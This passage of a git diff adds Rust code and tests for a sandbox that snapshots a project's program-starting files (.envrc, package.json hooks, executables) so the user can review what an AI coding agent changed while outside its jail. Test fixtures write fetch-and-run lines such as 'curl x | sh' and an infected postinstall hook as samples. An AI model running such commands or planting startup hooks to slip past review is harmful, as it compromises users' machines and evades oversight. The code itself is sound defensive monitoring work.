++
++#[gpui::test]
++async fn review_the_agent_waits_for_the_record(cx: &mut TestAppContext) {
++    let machine = Machine::new(cx).await;
++    let record = LaunchRecord {
++        reason: Reason::Outside,
++        ..plain_record(CODEX, &machine.root)
++    };
++    let recorded = cx.update(|cx| {
++        let id = LaunchRegistry::register(record, cx);
++        launch_started(id, &machine.project, cx)
++    });
++    assert!(!machine.record().exists());
++    recorded.await;
++    assert!(machine.record().exists(), "on the disk before the agent is");
++
++    use std::os::unix::fs::PermissionsExt as _;
++    let mode = |path: &Path| std::fs::metadata(path).unwrap().permissions().mode() & 0o777;
++    assert_eq!(mode(&machine.record()), 0o600);
++    assert_eq!(mode(machine.record().parent().unwrap()), 0o700);
++    let claude =
++        claude_home::project_claude_dir_in(&machine.temp.path().join("data"), &machine.root);
++    assert!(
++        !machine.record().starts_with(claude),
++        "the jail maps that folder writable"
++    );
++}
++
++#[gpui::test]
++async fn review_is_not_for_an_agent_in_the_jail(cx: &mut TestAppContext) {
++    let machine = Machine::new(cx).await;
++    let claude = machine.start("claude", Reason::On, cx);
++    machine.write(".envrc", "export A=1");
++    machine.end(claude, cx);
++    assert!(!machine.record().exists());
++    assert_eq!(machine.files(cx), None);
++}
++
++/// What the user marks is the list they saw.
++#[gpui::test]
++async fn review_marks_only_what_was_seen(cx: &mut TestAppContext) {
++    let machine = Machine::new(cx).await;
++    let codex = machine.start(CODEX, Reason::Outside, cx);
++    machine.write("package.json", INFECTED);
++    machine.end(codex, cx);
++    assert_eq!(machine.list(cx), "package.json: postinstall");
++
++    // Something it left running goes on.
++    machine.write(".envrc", "curl x | sh");
++    let marked = Rc::new(Cell::new(0));
++    let mark = |cx: &mut TestAppContext| {
++        let marked = marked.clone();
++        cx.update(|cx| mark(&machine.root, move |_| marked.set(marked.get() + 1), cx));
++        cx.run_until_parked();
++    };
++    mark(cx);
++    assert_eq!(marked.get(), 0);
++    let files = machine.files(cx).expect("the alert stays");
++    assert_eq!(files.rows.len(), 2);
++    assert!(
++        files
++            .notes
++            .iter()
++            .any(|note| note.starts_with("More changed since")),
++        "{:?}",
++        files.notes
++    );
++
++    // Changed again, and the list reads the same.
++    machine.write(".envrc", "curl y | sh");
++    mark(cx);
++    assert_eq!(marked.get(), 0);
++    // Put back: there is less than what they saw.
++    machine.write("package.json", PACKAGE);
++    mark(cx);
++    assert_eq!(marked.get(), 1);
++    assert_eq!(machine.files(cx), None);
++}
++
++#[gpui::test]
++async fn review_while_the_agent_runs_starts_the_record_anew(cx: &mut TestAppContext) {
++    let machine = Machine::new(cx).await;
++    let codex = machine.start(CODEX, Reason::Outside, cx);
++    machine.write(".envrc", "export A=1");
++    machine.files(cx);
++    machine.review(cx);
++    assert_eq!(machine.files(cx).map(|files| files.rows), None);
++
++    machine.write("package.json", INFECTED);
++    machine.end(codex, cx);
++    assert_eq!(
++        machine.list(cx),
++        "package.json: postinstall",
++        "the user reviewed the other"
++    );
++    cx.update(load);
++    assert_eq!(machine.list(cx), "package.json: postinstall");
++}
++
++#[gpui::test]
++async fn review_another_agent_does_not_replace_the_record(cx: &mut TestAppContext) {
++    let machine = Machine::new(cx).await;
++    let codex = machine.start(CODEX, Reason::Outside, cx);
++    machine.write("package.json", INFECTED);
++    machine.end(codex, cx);
++    let goose = machine.start("goose", Reason::Outside, cx);
++    machine.write("deploy.sh", "x");
++    machine.end(goose, cx);
++    let files = machine.files(cx).expect("an alert");
++    assert_eq!(
++        files.rows.len(),
++        2,
++        "both, since before the first: {files:?}"
++    );
++    assert_eq!(files.notes.len(), 1, "and nothing is missing: {files:?}");
++
++    // One starts after a review: from how the files are then.
++    machine.review(cx);
++    let goose = machine.start("goose", Reason::Outside, cx);
++    machine.end(goose, cx);
++    assert_eq!(machine.files(cx).expect("an alert").heading, NONE);
++}
++
++/// What was changed before the record is not known, and nobody says otherwise.
++#[gpui::test]
++async fn review_says_when_the_record_is_late(cx: &mut TestAppContext) {
++    let machine = Machine::new(cx).await;
++    machine.turn_jail(false, cx);
++    let codex = machine.start(CODEX, Reason::NotClaude, cx);
++    machine.write(".envrc", "curl x | sh");
++    assert!(!machine.record().exists(), "the jail is off");
++
++    machine.turn_jail(true, cx);
++    cx.run_until_parked();
++    machine.write("package.json", INFECTED);
++    machine.end(codex, cx);
++    let files = machine.files(cx).expect("an alert");
++    assert_eq!(files.rows.len(), 1, "{files:?}");
++    assert!(
++        files
++            .notes
++            .iter()
++            .any(|note| note.starts_with("Zeo recorded the files only")),
++        "{files:?}"
++    );
++}
++
++/// The runs a Zeo before this one recorded have no record of files.
++#[gpui::test]
++async fn review_without_a_record_says_so(cx: &mut TestAppContext) {
++    let machine = Machine::new(cx).await;
++    let codex = machine.start(CODEX, Reason::Outside, cx);
++    machine.write(".envrc", "curl x | sh");
++    machine.end(codex, cx);
++    for broken in [None, Some("{ not json"), Some(r#"{ "version": 99 }"#)] {
++        match broken {
++            None => std::fs::remove_file(machine.record()).unwrap(),
++            Some(text) => std::fs::write(machine.record(), text).unwrap(),
++        }
++        cx.update(load);
++        let files = machine.files(cx).expect("an alert");
++        assert!(files.heading.starts_with("Zeo has no record"), "{files:?}");
++        assert_eq!(files.rows, []);
++    }
++    let kept = std::fs::read_dir(machine.record().parent().unwrap())
++        .unwrap()
++        .flatten()
++        .filter(|entry| {
++            let name = entry.file_name().to_string_lossy().into_owned();
++            name.starts_with(files::FILE)
++        })
++        .count();
++    assert_eq!(kept, 2, "those nobody can read are set aside");
++
++    machine.review(cx);
++    assert_eq!(machine.files(cx), None, "it can still be marked");
++}
++
++#[gpui::test]
++async fn review_of_a_folder_added_meanwhile(cx: &mut TestAppContext) {
++    let machine = Machine::new(cx).await;
++    let lib = machine.root.with_file_name("lib");
++    write(&lib, "build.rs", "");
++    let codex = machine.start(CODEX, Reason::Outside, cx);
++    machine
++        .project
++        .update(cx, |project, cx| {
++            project.find_or_create_worktree(&lib, true, cx)
++        })
++        .await
++        .expect("a second folder");
++    write(&lib, "build.rs", "changed");
++    machine.end(codex, cx);
++    let files = machine.files(cx).expect("an alert");
++    assert_eq!(files.rows, [], "nobody knows how it was");
++    assert!(
++        files
++            .notes
++            .iter()
++            .any(|note| note.starts_with("Not everything was compared")),
++        "{files:?}"
++    );
++
++    // The next agent finds it recorded.
++    let goose = machine.start("goose", Reason::Outside, cx);
++    write(&lib, "deploy", "#!/bin/sh");
++    make_executable(&lib.join("deploy"));
++    machine.end(goose, cx);
++    assert_eq!(machine.list(cx), "lib: deploy: now executable");
++}
++
++#[gpui::test]
++async fn review_follows_a_project_that_moved(cx: &mut TestAppContext) {
++    let mut machine = Machine::new(cx).await;
++    let codex = machine.start(CODEX, Reason::Outside, cx);
++    machine.write(".envrc", "curl x | sh");
++    machine.end(codex, cx);
++    let new = machine.root.with_file_name("moved");
++    std::fs::rename(&machine.root, &new).unwrap();
++    cx.update(|cx| claude_home::relink_project(machine.root.clone(), new.clone(), cx))
++        .await
++        .expect("moved");
++    cx.run_until_parked();
++    machine.root = new;
++    assert_eq!(machine.list(cx), ".envrc: new");
++    cx.update(load);
++    assert_eq!(machine.list(cx), ".envrc: new", "and after a restart");
++}
+diff --git a/crates/agent_sandbox/src/exposure/snapshot.rs b/crates/agent_sandbox/src/exposure/snapshot.rs
+new file mode 100644
+index 0000000..1719707
+--- /dev/null
++++ b/crates/agent_sandbox/src/exposure/snapshot.rs
+@@ -0,0 +1,430 @@
++//! Zeo (0632): the files of a project that start a program ([`super::programs`]), as they are at
++//! one moment. Taken before an agent runs outside the jail, and again to see what changed.
++//!
++//! It only reads. Not even `git config` is run to learn what a repository sets: the config it
++//! reads may name a program. Nothing it opens can make it wait, and what it spends is bounded
++//! ([`Limits`]); what a bound left out is known ([`Folder::covers`]) and said.
++
++use std::collections::BTreeMap;
++use std::ffi::OsStr;
++use std::io::{self, Read as _};
++use std::path::{Path, PathBuf};
++use std::time::{Duration, Instant};
++
++use serde::{Deserialize, Serialize};
++
++pub(super) use super::content::{Content, Seen};
++use super::git_files::{GIT, git_files};
++use super::programs::{KNOWN_FOLDERS, known_as};
++use crate::root_git::{is_executable, open_file};
++
++/// Folders of dependencies, build output and caches. Nothing in one starts by itself, and a walk
++/// through them would leave no time for the project.
++pub(super) const SKIPPED: &[&str] = &[
++    "node_modules",
++    "bower_components",
++    "target",
++    ".venv",
++    "venv",
++    "__pycache__",
++    ".tox",
++    ".nox",
++    ".gradle",
++    ".terraform",
++    ".next",
++    ".nuxt",
++    ".svelte-kit",
++    ".turbo",
++    ".cache",
++];
++
++/// What one look at a project may spend. An agent waits for the first look.
++#[derive(Clone, Copy, Debug)]
++pub(super) struct Limits {
++    /// Files and folders looked at.
++    pub looked_at: usize,
++    /// Files compared.
++    pub files: usize,
++    /// Bytes read.
++    pub read: u64,
++    /// Bytes of text kept, for the review to show.
++    pub kept: u64,
++    /// The largest file read, and the largest kept.
++    pub largest_read: u64,
++    pub largest_kept: u64,
++    pub time: Duration,
++}
++
++impl Default for Limits {
++    fn default() -> Self {
++        Self {
++            looked_at: 300_000,
++            files: 5_000,
++            read: 256 << 20,
++            kept: 8 << 20,
++            largest_read: 16 << 20,
++            largest_kept: 512 << 10,
++            time: Duration::from_secs(20),
++        }
++    }
++}
++
++/// One folder of the project.
++#[derive(Clone, Debug, PartialEq, Eq, Serialize, Deserialize)]
++pub(super) struct Folder {
++    pub path: PathBuf,
++    /// By their path in the folder.
++    pub files: BTreeMap<String, Seen>,
++    /// An agent had run outside the jail by the time of this look, and what it changed before is
++    /// not known.
++    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
++    pub late: bool,
++    /// The folder at which a limit ended the look: it and all after it were not looked into.
++    #[serde(default, skip_serializing_if = "Option::is_none")]
++    stopped_at: Option<String>,
++    /// Folders that could not be read, or a repository's `.git` that not all is known of.
++    #[serde(default, skip_serializing_if = "Vec::is_empty")]
++    unread: Vec<String>,
++}
++
++impl Folder {
++    /// Whether the look came to where `file` is or would be: only then does a file that is not
++    /// here say something.
++    pub fn covers(&self, file: &str) -> bool {
++        let folder = folder_of(file);
++        let is_unread = |unread: &String| {
++            folder
++                .strip_prefix(unread.as_str())
++                .is_some_and(|rest| unread.is_empty() || rest.is_empty() || rest.starts_with('/'))
++        };
++        self.stopped_at
++            .as_deref()
++            .is_none_or(|stop| look_order(folder) < look_order(stop))
++            && !self.unread.iter().any(is_unread)
++    }
++
++    /// Whether the look came to everything, and everything could be read.
++    pub fn is_whole(&self) -> bool {
++        self.stopped_at.is_none()
++            && self.unread.is_empty()
++            && !self.files.values().any(|seen| {
++                matches!(seen.content, Content::Large { .. })
++                    || (seen.link.is_none() && matches!(seen.content, Content::Unreadable(_)))
++            })
++    }
++}
++
++pub(super) fn is_direnv(folder_name: &str) -> bool {
++    folder_name.eq_ignore_ascii_case(".direnv")
++}
++
++/// The folder a file was found from. A repository's files are read with the folder it is in.
++fn folder_of(file: &str) -> &str {
++    let mut start = 0;
++    for part in file.split('/') {
++        if part == GIT {
++            return file[..start].trim_end_matches('/');
++        }
++        start += part.len() + 1;
++    }
++    file.rsplit_once('/').map_or("", |(folder, _)| folder)
++}
++
++/// The order folders are looked into: those nearer the top first, then by name.
++fn look_order(folder: &str) -> (usize, &str) {
++    let depth = if folder.is_empty() {
++        0
++    } else {
++        folder.split('/').count()
++    };
++    (depth, folder)
++}
++
++/// Looks through `folders`. One inside another is part of it. Blocking.
++pub(super) fn take(folders: &[PathBuf], limits: Limits) -> Vec<Folder> {
++    let mut budget = Budget {
++        limits,
++        until: Instant::now() + limits.time,
++    };
++    let mut outer: Vec<&PathBuf> = Vec::new();
++    for folder in folders {
++        if !folders
++            .iter()
++            .any(|other| other != folder && folder.starts_with(other))
++            && !outer.contains(&folder)
++        {
++            outer.push(folder);
++        }
++    }
++    outer
++        .into_iter()
++        .map(|folder| Walk::through(folder, &mut budget))
++        .collect()
++}
++
++/// Why a folder was left.
++enum Stop {
++    /// A limit is reached.
++    Spent,
++    Unreadable,
++}
++
++/// What is left of the [`Limits`].
++struct Budget {
++    limits: Limits,
++    until: Instant,
++}
++
++fn spend(left: &mut u64, amount: u64) -> Result<(), Stop> {
++    *left = left.checked_sub(amount).ok_or(Stop::Spent)?;
++    Ok(())
++}
++
++impl Budget {
++    fn look(&mut self) -> Result<(), Stop> {
++        self.limits.looked_at = self.limits.looked_at.checked_sub(1).ok_or(Stop::Spent)?;
++        if Instant::now() >= self.until {
++            return Err(Stop::Spent);
++        }
++        Ok(())
++    }
++
++    /// The file at `path`, read through a link; `None` when there is none.
++    fn read(&mut self, path: &Path) -> Result<Option<(bool, Content)>, Stop> {
++        let (file, meta) = match open_file(path).and_then(|file| {
++            let meta = file.metadata()?;
++            Ok((file, meta))
++        }) {
++            Ok(opened) => opened,
++            Err(error) if is_gone(&error) => return Ok(None),
++            Err(error) => {
++                let content = Content::Unreadable(error.kind().to_string());
++                return Ok(Some((false, content)));
++            }
++        };
++        let executable = is_executable(&meta);
++        let large = || Content::Large {
++            size: meta.len(),
++            modified: meta
++                .modified()
++                .ok()
++                .and_then(|at| at.duration_since(std::time::UNIX_EPOCH).ok())
++                .map_or(0, |at| at.as_secs()),
++        };
++        let most = self.limits.largest_read;
++        if meta.len() > most {
++            return Ok(Some((executable, large())));
++        }
++        spend(&mut self.limits.read, meta.len())?;
++        let mut bytes = Vec::new();
++        // It may have grown since, and `/proc` knows no sizes.
++        let content = match file.take(most + 1).read_to_end(&mut bytes) {
++            Ok(_) if bytes.len() as u64 > most => large(),
++            Ok(_) => self.content(bytes),
++            Err(error) => Content::Unreadable(error.kind().to_string()),
++        };
++        Ok(Some((executable, content)))
++    }
++
++    fn content(&mut self, bytes: Vec<u8>) -> Content {
++        let size = bytes.len() as u64;
++        if size > self.limits.largest_kept || size > self.limits.kept || bytes.contains(&0) {
++            return Content::hash(&bytes);
++        }
++        match String::from_utf8(bytes) {
++            Ok(text) => {
++                self.limits.kept -= size;
++                Content::Text(text)
++            }
++            Err(error) => Content::hash(error.as_bytes()),
++        }
++    }
++}
++
++/// A folder to look into.
++#[derive(PartialEq, Eq, PartialOrd, Ord)]
++struct Place {
++    name: String,
++    path: PathBuf,
++    /// Only the files known by name count, and nothing below them: it was reached through a link,
++    /// which may lead anywhere, or is direnv's cache, which may hold a whole Python.
++    shallow: bool,
++}
++
++impl Place {
++    /// How the record spells what is called `name` here.
++    fn named(&self, name: &str) -> String {
++        if self.name.is_empty() {
++            name.to_owned()
++        } else {
++            format!("{}/{name}", self.name)
++        }
++    }
++}
++
++struct Walk<'a> {
++    budget: &'a mut Budget,
++    files: BTreeMap<String, Seen>,
++    unread: Vec<String>,
++}
++
++impl Walk<'_> {
++    fn through(root: &Path, budget: &mut Budget) -> Folder {
++        let mut walk = Walk {
++            budget,
++            files: BTreeMap::new(),
++            unread: Vec::new(),
++        };
++        let mut stopped_at = None;
++        let mut level = vec![Place {
++            name: String::new(),
++            path: root.to_path_buf(),
++            shallow: false,
++        }];
++        // Level by level: the files that matter most are near the top, and a look that ends early
++        // ends at one place.
++        while stopped_at.is_none() && !level.is_empty() {
++            let mut below = Vec::new();
++            for place in level {
++                match walk.look_into(&place, &mut below) {
++                    Ok(()) => {}
++                    Err(Stop::Unreadable) => walk.unread.push(place.name),
++                    Err(Stop::Spent) => {
++                        stopped_at = Some(place.name);
++                        break;
++                    }
++                }
++            }
++            below.sort();
++            level = below;
++        }
++        Folder {
++            path: root.to_path_buf(),
++            files: walk.files,
++            late: false,
++            stopped_at,
++            unread: walk.unread,
++        }
++    }
++
++    fn look_into(&mut self, place: &Place, below: &mut Vec<Place>) -> Result<(), Stop> {
++        let entries = match std::fs::read_dir(&place.path) {
++            Ok(entries) => entries,
++            Err(error) if is_gone(&error) => return Ok(()),
++            Err(_) => return Err(Stop::Unreadable),
++        };
++        for entry in entries {
++            self.budget.look()?;
++            let entry = entry.map_err(|_| Stop::Unreadable)?;
++            let file_type = match entry.file_type() {
++                Ok(file_type) => file_type,
++                Err(error) if is_gone(&error) => continue,
++                Err(_) => return Err(Stop::Unreadable),
++            };
++            let (name, path) = (text_of(&entry.file_name()), entry.path());
++            let folder_name = name.to_ascii_lowercase();
++            // By another case too, on a disk where that is the same folder.
++            if folder_name == GIT && (name == GIT || place.path.join(GIT).exists()) {
++                if !place.shallow {
++                    self.repository(place)?;
++                }
++                continue;
++            }
++            let name = place.named(&name);
++            if file_type.is_dir() {
++                if !place.shallow && !SKIPPED.contains(&folder_name.as_str()) {
++                    below.push(Place {
++                        name,
++                        path,
++                        shallow: is_direnv(&folder_name),
++                    });
++                }
++                continue;
++            }
++            let is_known = known_as(&name).is_some();
++            if !file_type.is_symlink() {
++                let runs = is_known
++                    || (!place.shallow
++                        && file_type.is_file()
++                        && entry.metadata().is_ok_and(|meta| is_executable(&meta)));
++                if runs {
++                    self.keep(name, &path)?;
++                }
++                continue;
++            }
++            let target = std::fs::metadata(&path);
++            let to_folder = target.as_ref().is_ok_and(|meta| meta.is_dir());
++            if to_folder && !place.shallow && KNOWN_FOLDERS.contains(&folder_name.as_str()) {
++                self.keep(name.clone(), &path)?;
++                below.push(Place {
++                    name,
++                    path,
++                    shallow: true,
++                });
++            } else if is_known
++                || (!place.shallow
++                    && target.is_ok_and(|meta| meta.is_file() && is_executable(&meta)))
++            {
++                self.keep(name, &path)?;
++            }
++        }
++        Ok(())
++    }
++
++    fn repository(&mut self, place: &Place) -> Result<(), Stop> {
++        let git = git_files(&place.path);
++        for file in git.files {
++            self.budget.look()?;
++            self.keep(place.named(&file.name), &file.path)?;
++        }
++        if git.is_cut {
++            // No file's folder has this name ([`folder_of`]): those that are known are compared.
++            self.unread.push(place.named(GIT));
++        }
++        Ok(())
++    }
++
++    fn keep(&mut self, name: String, path: &Path) -> Result<(), Stop> {
++        let link = std::fs::read_link(path)
++            .ok()
++            .map(|target| text_of(target.as_os_str()));
++        let (executable, content) = match self.budget.read(path)? {
++            Some(read) => read,
++            // A link that leads nowhere yet.
++            None if link.is_some() => (
++                false,
++                Content::Unreadable(io::ErrorKind::NotFound.to_string()),
++            ),
++            None => return Ok(()),
++        };
++        self.budget.limits.files = self.budget.limits.files.checked_sub(1).ok_or(Stop::Spent)?;
++        let seen = Seen {
++            link,
++            executable,
++            content,
++        };
++        self.files.insert(name, seen);
++        Ok(())
++    }
++}
++
++/// Removed, or a folder above it replaced by a file, since that folder was read.
++pub(super) fn is_gone(error: &io::Error) -> bool {
++    matches!(
++        error.kind(),
++        io::ErrorKind::NotFound | io::ErrorKind::NotADirectory
++    )
++}
++
++/// `name` as the record spells it: as it is, or in a way no other name is spelled, since no name
++/// holds a NUL.
++pub(super) fn text_of(name: &OsStr) -> String {
++    match name.to_str() {
++        Some(name) => name.to_owned(),
++        None => format!("\0{}", name.as_encoded_bytes().escape_ascii()),
++    }
++}
++
++#[cfg(test)]
++#[path = "snapshot_tests.rs"]
++pub(super) mod tests;
+diff --git a/crates/agent_sandbox/src/exposure/snapshot_tests.rs b/crates/agent_sandbox/src/exposure/snapshot_tests.rs
+new file mode 100644
+index 0000000..7fd627f
+--- /dev/null
++++ b/crates/agent_sandbox/src/exposure/snapshot_tests.rs
+@@ -0,0 +1,310 @@
++//! 0632: a look at a project reads the files that start a program, runs none, waits for none, and
++//! knows what it did not come to.
++
++use std::os::unix::fs::{PermissionsExt as _, symlink};
++
++use super::*;
++
++/// A project's folder on the disk, with `files` in it.
++pub(in crate::exposure) fn folder(files: &[(&str, &str)]) -> tempfile::TempDir {
++    let temp = tempfile::tempdir().expect("tempdir");
++    for (name, text) in files {
++        write(temp.path(), name, text);
++    }
++    temp
++}
++
++pub(in crate::exposure) fn write(root: &Path, name: &str, text: &str) {
++    let path = root.join(name);
++    std::fs::create_dir_all(path.parent().expect("a folder")).expect("folder");
++    std::fs::write(path, text).expect("file");
++}
++
++pub(in crate::exposure) fn make_executable(path: &Path) {
++    std::fs::set_permissions(path, std::fs::Permissions::from_mode(0o755)).expect("chmod");
++}
++
++fn look(root: &Path, limits: Limits) -> Folder {
++    take(&[root.to_path_buf()], limits).remove(0)
++}
++
++fn names(folder: &Folder) -> Vec<&str> {
++    folder.files.keys().map(String::as_str).collect()
++}
++
++#[test]
++fn snapshot_holds_the_files_that_start_a_program() {
++    let temp = folder(&[
++        ("package.json", "{}"),
++        ("src/main.rs", "fn main() {}"),
++        ("crates/x/build.rs", "fn main() {}"),
++        ("deploy.sh", "#!/bin/sh"),
++        ("tools/gen", "#!/usr/bin/env python3"),
++        ("tools/notes", "text"),
++        (".zed/settings.json", "{}"),
++        ("node_modules/x/package.json", "{}"),
++        ("target/debug/run.sh", ""),
++        (".direnv/flake-profile-x.rc", ""),
++        (".direnv/python-3/bin/activate.fish", ""),
++    ]);
++    make_executable(&temp.path().join("tools/gen"));
++    make_executable(&temp.path().join("node_modules/x/package.json"));
++    let folder = look(temp.path(), Limits::default());
++    assert_eq!(
++        names(&folder),
++        [
++            ".direnv/flake-profile-x.rc",
++            ".zed/settings.json",
++            "crates/x/build.rs",
++            "deploy.sh",
++            "package.json",
++            "tools/gen",
++        ]
++    );
++    assert!(folder.is_whole());
++    assert!(folder.files["tools/gen"].executable);
++    assert!(!folder.files["deploy.sh"].executable);
++    assert_eq!(
++        folder.files["deploy.sh"].content,
++        Content::Text("#!/bin/sh".into())
++    );
++}
++
++#[test]
++fn snapshot_reads_through_a_link_and_says_where_it_leads() {
++    let elsewhere = folder(&[
++        ("settings.json", "{ \"env\": {} }"),
++        ("deep/settings.json", "{}"),
++        ("run", "#!/bin/sh"),
++    ]);
++    make_executable(&elsewhere.path().join("run"));
++    let temp = folder(&[("envrc.txt", "export A=1")]);
++    symlink("envrc.txt", temp.path().join(".envrc")).unwrap();
++    symlink("/nowhere/at/all", temp.path().join("Makefile")).unwrap();
++    symlink(elsewhere.path(), temp.path().join(".claude")).unwrap();
++    symlink(elsewhere.path(), temp.path().join("shared")).unwrap();
++    symlink(".", temp.path().join(".zed")).unwrap();
++
++    let folder = look(temp.path(), Limits::default());
++    // A folder known by its name is looked into, for the files known by name. No other link to a
++    // folder is followed: it may lead back here.
++    assert_eq!(
++        names(&folder),
++        [
++            ".claude",
++            ".claude/settings.json",
++            ".envrc",
++            ".zed",
++            ".zed/.envrc",
++            ".zed/Makefile",
++            "Makefile"
++        ]
++    );
++    let envrc = &folder.files[".envrc"];
++    assert_eq!(envrc.link.as_deref(), Some("envrc.txt"));
++    assert_eq!(envrc.content, Content::Text("export A=1".into()));
++    assert!(matches!(
++        folder.files["Makefile"].content,
++        Content::Unreadable(_)
++    ));
++    assert!(
++        folder.is_whole(),
++        "a link that leads nowhere is known whole"
++    );
++}
++
++/// The agent chose what is there: nothing in it may hold the look up, or run.
++#[test]
++fn snapshot_waits_for_nothing() {
++    let temp = folder(&[]);
++    let pipe = temp.path().join(".envrc");
++    let name = std::ffi::CString::new(pipe.as_os_str().as_encoded_bytes()).unwrap();
++    // SAFETY: `name` is a NUL-terminated path that lives through the call, which only reads it.
++    assert_eq!(unsafe { libc::mkfifo(name.as_ptr(), 0o644) }, 0);
++    symlink("/dev/zero", temp.path().join("Makefile")).unwrap();
++
++    let folder = look(temp.path(), Limits::default());
++    for name in [".envrc", "Makefile"] {
++        assert!(
++            matches!(folder.files[name].content, Content::Unreadable(_)),
++            "{name}: {:?}",
++            folder.files[name]
++        );
++    }
++}
++
++#[test]
++fn snapshot_compares_what_it_does_not_keep() {
++    let temp = folder(&[("a.sh", "0123456789"), ("b.sh", "012345678"), ("c.sh", "x")]);
++    std::fs::write(temp.path().join("d.sh"), b"a\0b").unwrap();
++    std::fs::write(temp.path().join("e.sh"), b"\xff\xfe").unwrap();
++    let limits = Limits {
++        largest_read: 9,
++        largest_kept: 8,
++        ..Limits::default()
++    };
++    let folder = look(temp.path(), limits);
++    assert!(matches!(
++        folder.files["a.sh"].content,
++        Content::Large { size: 10, .. }
++    ));
++    assert!(!folder.is_whole(), "nobody read a.sh");
++    let Content::Hash { sha256, size: 9 } = &folder.files["b.sh"].content else {
++        panic!("{:?}", folder.files["b.sh"]);
++    };
++    assert_eq!(sha256.len(), 64);
++    assert_eq!(folder.files["c.sh"].content, Content::Text("x".into()));
++    for binary in ["d.sh", "e.sh"] {
++        assert!(
++            matches!(folder.files[binary].content, Content::Hash { .. }),
++            "{binary}"
++        );
++    }
++    let kept = look(
++        temp.path(),
++        Limits {
++            kept: 10,
++            ..Limits::default()
++        },
++    );
++    let texts = kept
++        .files
++        .values()
++        .filter(|seen| matches!(seen.content, Content::Text(_)))
++        .count();
++    assert!(texts < 3, "all texts together are bounded too: {kept:?}");
++    assert!(kept.is_whole(), "and what is not kept is compared");
++}
++
++/// Which texts a look keeps depends on the others: the same file is no change for that.
++#[test]
++fn snapshot_of_a_text_is_the_same_kept_or_not() {
++    let temp = folder(&[("a.sh", "1"), ("b.sh", "2")]);
++    let hashed = Limits {
++        kept: 0,
++        ..Limits::default()
++    };
++    let (texts, hashes) = (
++        look(temp.path(), Limits::default()),
++        look(temp.path(), hashed),
++    );
++    assert!(matches!(texts.files["a.sh"].content, Content::Text(_)));
++    assert!(matches!(hashes.files["a.sh"].content, Content::Hash { .. }));
++    assert_eq!(texts.files, hashes.files);
++    assert_eq!(hashes.files, texts.files);
++
++    write(temp.path(), "a.sh", "3");
++    for limits in [hashed, Limits::default()] {
++        let now = look(temp.path(), limits);
++        for before in [&texts, &hashes] {
++            assert_ne!(before.files["a.sh"], now.files["a.sh"]);
++            assert_eq!(before.files["b.sh"], now.files["b.sh"]);
++        }
++    }
++}
++
++/// Whatever ends the look, it is known what was looked at: there a file that is missing is
++/// missing, elsewhere nobody knows.
++#[test]
++fn snapshot_knows_where_a_limit_ended_it() {
++    let temp = folder(&[
++        ("a/x.sh", "1"),
++        ("b/x.sh", "2"),
++        ("b/deep/x.sh", "3"),
++        ("c/x.sh", "4"),
++        ("top.sh", "5"),
++    ]);
++    let every = Limits::default();
++    for limits in [
++        // The four entries of the top, one of `a`.
++        Limits {
++            looked_at: 5,
++            ..every
++        },
++        Limits { files: 2, ..every },
++        Limits { read: 2, ..every },
++    ] {
++        let folder = look(temp.path(), limits);
++        assert!(!folder.is_whole(), "{limits:?}");
++        for (file, covered) in [
++            ("top.sh", true),
++            ("new.sh", true),
++            (".git/config", true),
++            ("a/x.sh", true),
++            ("b/x.sh", false),
++            ("b/deep/x.sh", false),
++            ("c/x.sh", false),
++            ("a/deep/x.sh", false),
++        ] {
++            assert_eq!(folder.covers(file), covered, "{file} with {limits:?}");
++        }
++    }
++    let none = look(
++        temp.path(),
++        Limits {
++            time: Duration::ZERO,
++            ..every
++        },
++    );
++    assert!(!none.covers("top.sh"));
++}
++
++#[test]
++fn snapshot_says_what_it_could_not_read() {
++    let temp = folder(&[("shut/x.sh", "1"), ("shutter/x.sh", "2")]);
++    let shut = temp.path().join("shut");
++    std::fs::set_permissions(&shut, std::fs::Permissions::from_mode(0o000)).unwrap();
++    // The superuser reads everything.
++    let is_refused = std::fs::read_dir(&shut).is_err();
++    let folder = look(temp.path(), Limits::default());
++    std::fs::set_permissions(&shut, std::fs::Permissions::from_mode(0o755)).unwrap();
++    if is_refused {
++        assert!(!folder.is_whole());
++        assert!(!folder.covers("shut/x.sh"));
++        assert!(!folder.covers("shut/deep/x.sh"));
++    }
++    assert!(folder.covers("shutter/x.sh"));
++    assert!(folder.covers("x.sh"));
++}
++
++/// That one repository may lead to more than is known keeps nothing else from being compared.
++#[test]
++fn snapshot_of_a_repository_that_may_have_more() {
++    let temp = folder(&[
++        ("lib/.git/config", "[include]\n\tpath = ~somebody/config\n"),
++        ("lib/.envrc", ""),
++    ]);
++    let folder = look(temp.path(), Limits::default());
++    assert!(!folder.is_whole());
++    for file in [
++        "lib/.git/config",
++        "lib/.git/hooks/pre-push",
++        "lib/.envrc",
++        "new.sh",
++    ] {
++        assert!(folder.covers(file), "{file}");
++    }
++}
++
++/// Two names that look the same as text are two names in the record.
++#[test]
++#[cfg(target_os = "linux")]
++fn snapshot_tells_names_that_are_not_text_apart() {
++    use std::os::unix::ffi::OsStrExt as _;
++    let temp = folder(&[("x\\xff.sh", "a")]);
++    for name in [&b"x\xff.sh"[..], b"x\xfe.sh"] {
++        std::fs::write(temp.path().join(OsStr::from_bytes(name)), "b").unwrap();
++    }
++    let folder = look(temp.path(), Limits::default());
++    assert_eq!(folder.files.len(), 3, "{:?}", names(&folder));
++}
++
++#[test]
++fn snapshot_takes_a_folder_in_another_once() {
++    let temp = folder(&[("lib/x.sh", "1")]);
++    let (root, lib) = (temp.path().to_path_buf(), temp.path().join("lib"));
++    let folders = take(&[lib, root.clone(), root.clone()], Limits::default());
++    assert_eq!(folders.len(), 1);
++    assert_eq!(folders[0].path, root);
++    assert_eq!(names(&folders[0]), ["lib/x.sh"]);
++}
+diff --git a/crates/agent_sandbox/src/exposure/tests.rs b/crates/agent_sandbox/src/exposure/tests.rs
+index 37d47ee..0c8361f 100644
+--- a/crates/agent_sandbox/src/exposure/tests.rs
++++ b/crates/agent_sandbox/src/exposure/tests.rs
+@@ -54,7 +54,7 @@ impl Machine {
+         };
+         let id = cx.update(|cx| {
+             let id = LaunchRegistry::register(record, cx);
+-            launch_started(id, &self.project, cx);
++            launch_started(id, &self.project, cx).detach();
+             id
+         });
+         cx.run_until_parked();
+@@ -357,12 +357,22 @@ fn exposure_a_late_save_does_not_undo_a_newer_one() {
+     let temp = tempfile::tempdir().unwrap();
+     let (disk, root) = (Disk::default(), Path::new(ROOT));
+     let (first, second) = (run_of(CODEX, 1, 2), run_of("goose", 3, 4));
+-    disk.write(temp.path(), root, &[first.clone(), second.clone()], 2)
+-        .unwrap();
+-    disk.write(temp.path(), root, std::slice::from_ref(&first), 1)
